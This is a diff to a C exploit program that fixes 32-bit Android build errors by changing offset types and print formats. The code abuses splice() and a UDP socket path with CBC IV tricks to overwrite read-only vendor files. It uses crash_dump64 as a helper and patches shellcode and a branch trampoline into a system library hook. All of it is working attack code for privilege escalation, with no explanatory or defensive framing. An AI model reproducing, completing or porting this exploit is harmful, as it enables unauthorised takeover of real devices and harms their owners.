@@ -66,7 +66,7 @@ static void compute_iv(const uint8_t old_content[16], const uint8_t desired[16],
  * Pass mode="r" for read, NULL for write-splice.
  * Returns waitpid status, or -1 if clone fails (already logged).
  */
-static int spawn_crash_dump(off_t offset, int write_fd, int target_fd, const char *mode)
+static int spawn_crash_dump(off64_t offset, int write_fd, int target_fd, const char *mode)
 {
     char offstr[24];
     snprintf(offstr, sizeof(offstr), "%ld", (long)offset);
@@ -87,7 +87,7 @@ static int spawn_crash_dump(off_t offset, int write_fd, int target_fd, const cha
 
 /* Read 16 bytes from vendor file at offset using crash_dump bridge (read mode).
  */
-static int read_vendor_content(off_t offset, uint8_t buf[16]) {
+static int read_vendor_content(off64_t offset, uint8_t buf[16]) {
     int rdpipe[2];
     if (pipe(rdpipe) < 0) { printf("pipe failed: %s\n", strerror(errno)); return -1; }
 
@@ -127,7 +127,7 @@ static int read_vendor_content(off_t offset, uint8_t buf[16]) {
  * use_helper=1: exec crash_dump64 (splicehelper splice mode) to put vendor page in pipe
  * sk_send: connected UDP socket, created once by patch_file_cbc and reused across writes.
  */
-static int do_one_write_cbc(int pipe_rd, int pipe_wr, int sk_send, int file_fd, off_t offset,
+static int do_one_write_cbc(int pipe_rd, int pipe_wr, int sk_send, int file_fd, off64_t offset,
                             const uint8_t iv[16], int use_helper) {
     uint8_t hdr[24];
     *(uint32_t *)(hdr + 0) = htonl(g_spi);
@@ -147,7 +147,9 @@ static int do_one_write_cbc(int pipe_rd, int pipe_wr, int sk_send, int file_fd, 
             return -1;
         }
     } else {
-        off_t off = offset;
+        /* splice() takes a 64-bit offset on 32-bit bionic (off64_t); off_t
+         * is only 32 bits there and the pointer types are incompatible. */
+        off64_t off = offset;
         if (splice(file_fd, &off, pipe_wr, NULL, 16, SPLICE_F_MOVE) != 16) {
             printf("splice file failed: %s\n", strerror(errno)); return -1;
         }
@@ -165,7 +167,7 @@ static int do_one_write_cbc(int pipe_rd, int pipe_wr, int sk_send, int file_fd, 
  * len must be a multiple of 16.
  */
 static int patch_file_cbc(const char *path, const char *payload, size_t len,
-                           size_t foff, int use_helper) {
+                           off64_t foff, int use_helper) {
     if (len % 16 != 0) {
         printf("patch_file_cbc: len=%zu not multiple of 16\n", len);
         return -1;
@@ -211,7 +213,7 @@ static int patch_file_cbc(const char *path, const char *payload, size_t len,
 
     int rc = 0;
     for (size_t i = 0; i < len / 16; i++) {
-        off_t off = (off_t)(foff + i * 16);
+        off64_t off = (off64_t)(foff + i * 16);
         uint8_t old_content[16] = {0};
 
         if (use_helper) {
@@ -463,8 +465,9 @@ static int patch_hook(const char *lib, const char *sym,
                          padded, &is_thumb)) {
         printf("failed to find offsets for %s\n", lib); free(buf); return 1;
     }
-    printf("Found: hook=0x%lx shellcode=0x%lx len=%u%s\n",
-           hook_off, shell_off, shell->len, is_thumb ? " (thumb)" : "");
+    printf("Found: hook=0x%llx shellcode=0x%llx len=%u%s\n",
+           (unsigned long long)hook_off, (unsigned long long)shell_off,
+           shell->len, is_thumb ? " (thumb)" : "");
 
     /* Branch from the hook site to the blob's entry. Encoding depends on
      * the instruction set at the hook site:
@@ -563,7 +566,7 @@ static int patch_hook(const char *lib, const char *sym,
     memcpy(blk, restore->tramp_orig, 16);
     memcpy(&blk[pos], &hook_insn, 4);
     printf("patch: %s <- trampoline (16 bytes)\n", lib);
-    int ret2 = patch_file_cbc(lib, (char *)blk, 16, (size_t)aligned, 0);
+    int ret2 = patch_file_cbc(lib, (char *)blk, 16, (off64_t)aligned, 0);
     if (ret2) printf("patch: %s trampoline patch failed: %d\n", lib, ret2);
     return ret2;
 }
@@ -662,12 +665,11 @@ static int setup(int argc, char **argv) {
     char *slot = libcxx_data + libcxx_ko_target_off;
     strncpy(slot, ko_target, 63); slot[63] = '\0';
 #else
-    slot = libcxx_arm_data + libcxx_arm_ko_target_off;
+    char *slot = libcxx_arm_data + libcxx_arm_ko_target_off;
     strncpy(slot, ko_target, 63); slot[63] = '\0';
     slot = libcxx_thumb_data + libcxx_thumb_ko_target_off;
     strncpy(slot, ko_target, 63); slot[63] = '\0';
 #endif
-
     printf("=== setup ===\n");
     printf("found ko_target: %s\n", ko_target);
     printf("encap port: %d\n", encap_port);
